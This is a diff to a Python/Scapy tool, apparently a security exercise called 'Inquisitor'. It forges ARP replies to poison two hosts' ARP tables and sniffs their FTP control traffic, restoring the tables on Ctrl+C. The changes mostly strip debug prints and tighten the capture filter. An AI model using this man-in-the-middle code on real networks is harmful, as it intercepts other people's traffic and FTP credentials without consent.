@@ -34,11 +34,6 @@ def validate_mac(value):
 
     return value
 
-def display_interface_info(interface):
-    print(f"Interface: {interface}")
-    print(f"Local IP: {get_if_addr(interface)}")
-    print(f"Local MAC: {get_if_hwaddr(interface)}")
-
 def build_arp_packet(claimed_ip, recipient_ip, recipient_mac, attacker_mac):
     return ARP(
         op=2,
@@ -74,7 +69,7 @@ def inspect_ftp_packet(packet):
 def capture_packets(interface):
     sniff(
         iface=interface,
-        filter="tcp port 21",
+        filter="ip and tcp dst port 21",
         prn=inspect_ftp_packet,
         store=False,
         timeout=2
@@ -86,21 +81,10 @@ def main():
 
     conf.use_pcap = True
 
-    if not conf.use_pcap:
-        print("Error: libpcap unavailable.")
-        return
-
-    display_interface_info(interface)
-    print(f"Source IP: {args.ip_src}")
-    print(f"Source MAC: {args.mac_src}")
-    print(f"Target IP: {args.ip_target}")
-    print(f"Target MAC: {args.mac_target}")
-
     attacker_mac = get_if_hwaddr(interface)
+
     packet_to_src = build_arp_packet(args.ip_target, args.ip_src, args.mac_src, attacker_mac)
     packet_to_target = build_arp_packet(args.ip_src, args.ip_target, args.mac_target, attacker_mac)
-    packet_to_src.show()
-    packet_to_target.show()
 
     stop_requested = False
 
@@ -109,7 +93,9 @@ def main():
         stop_requested = True
 
     previous_handler = signal.signal(signal.SIGINT, request_stop)
-    print("Sending ARP replies and capturing FTP control traffic. Press Ctrl+C to restore the ARP tables.")
+
+    print("Inquisitor running. Press Ctrl+C to stop.")
+
     try:
         while not stop_requested:
             send_arp_packet(packet_to_src, interface)
@@ -117,7 +103,7 @@ def main():
             capture_packets(interface)
     finally:
         try:
-            print("\nStopping ARP poisoning.")
+            print("\nStopping Inquisitor...")
             restore_arp(args, interface)
             print("ARP restoration packets sent.")
         finally:
